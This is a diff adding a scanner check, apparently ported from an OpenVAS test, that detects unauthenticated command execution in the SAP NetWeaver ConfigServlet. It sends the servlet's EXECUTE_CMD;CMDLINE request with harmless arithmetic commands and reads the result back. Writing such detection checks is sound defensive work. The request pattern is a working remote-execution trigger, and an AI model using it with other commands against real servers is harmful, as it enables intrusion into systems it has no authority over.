@@ -1,0 +1,96 @@
+# SAP NetWeaver ConfigServlet remote command execution (SAP notes 1503579, 1616259; no CVE)
+#
+# The CTC component's ConfigServlet runs a command line given in the URL without authentication:
+#   /ctc/servlet/ConfigServlet/?param=com.sap.ctc.util.FileSystemConfig;EXECUTE_CMD;CMDLINE=<cmd>
+# and returns its output in the page. The reference check runs id / ipconfig style commands.
+#
+# Detection (QoD 97): CMDLINE is a plain program with arguments (the servlet starts a process,
+# no shell), so the proof is a computed value, not shell syntax: `expr A - B` (Unix) and, if
+# that prints nothing, `cmd /c set /a A-B` (Windows) with two random 6-digit operands. The
+# difference is never in the request, so a page that reflects the URL cannot match; only a host
+# that ran the program prints it. Read-only, nothing is written.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_sap_netweaver_portal_rce_04_13.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.103700).
+uid: f649dc5a-169f-4728-b343-915fab8854b4
+name: "SAP NetWeaver ConfigServlet unauthenticated remote command execution"
+description: |
+  The ConfigServlet of the SAP NetWeaver Java CTC component executes the command line given in the
+  CMDLINE parameter without authentication. The check requests the servlet with a command that
+  prints the difference of two random numbers (expr on Unix, set /a through cmd on Windows). The
+  finding fires only when that computed difference is in the page, which proves the server ran the
+  command; a page that echoes the request cannot contain it. Nothing is written on the target.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [sap, netweaver, configservlet, rce, command-execution, pre-auth, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://launchpad.support.sap.com/#/notes/1503579"
+  - "https://launchpad.support.sap.com/#/notes/1616259"
+  # OpenVAS/Greenbone NASL 2013/gb_sap_netweaver_portal_rce_04_13.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-r1
+    action: set_var
+    var_name: r1
+    var_value: {status: 0, body: ""}
+
+  - id: init-r2
+    action: set_var
+    var_name: r2
+    var_value: {status: 0, body: ""}
+
+  - id: build
+    action: script
+    store_as: p
+    code: |
+      let a = rand_int(800000, 999999);
+      let b = rand_int(100000, 299999);
+      #{ a: "" + a, b: "" + b, diff: "" + (a - b) }
+
+  - id: probe-unix
+    action: http_request
+    port: "{{port}}"
+    method: GET
+    path: "/ctc/servlet/ConfigServlet/?param=com.sap.ctc.util.FileSystemConfig;EXECUTE_CMD;CMDLINE=expr%20{{p.a}}%20-%20{{p.b}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: r1
+
+  - id: probe-windows
+    action: http_request
+    port: "{{port}}"
+    method: GET
+    path: "/ctc/servlet/ConfigServlet/?param=com.sap.ctc.util.FileSystemConfig;EXECUTE_CMD;CMDLINE=cmd%20/c%20set%20/a%20{{p.a}}-{{p.b}}"
+    tls_insecure: true
+    follow_redirects: false
+    condition: "type_of(r1.body) == \"string\" && ereg(\"(^|[^0-9])\" + p.diff + \"([^0-9]|$)\", r1.body) == false"
+    store_as: r2
+
+  - id: verdict
+    action: script
+    store_as: ok
+    code: |
+      let pat = "(^|[^0-9])" + p.diff + "([^0-9]|$)";
+      if type_of(r1.body) == "string" && ereg(pat, r1.body) { #{ hit: true, via: "expr", body: r1.body } }
+      else if type_of(r2.body) == "string" && ereg(pat, r2.body) { #{ hit: true, via: "set /a", body: r2.body } }
+      else { #{ hit: false, via: "", body: "" } }
+
+  - id: report
+    action: match
+    source: ok.body
+    pattern: "(^|[^0-9])[0-9]{6}([^0-9]|$)"
+    condition: "ok.hit == true"
+    on_match:
+      finding:
+        title: "SAP NetWeaver ConfigServlet unauthenticated command execution"
+        description: "The ConfigServlet executed the command line given in CMDLINE without authentication: the page contained the computed value {{p.diff}}."
+        remediation: "Apply SAP notes 1503579 and 1616259 and restrict /ctc/servlet/ConfigServlet to administrators."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "GET /ctc/servlet/ConfigServlet/?param=com.sap.ctc.util.FileSystemConfig;EXECUTE_CMD;CMDLINE=<{{ok.via}} {{p.a}} {{p.b}}> returned the computed difference {{p.diff}} at {{target_host}}:{{port}}"
+      stop: true
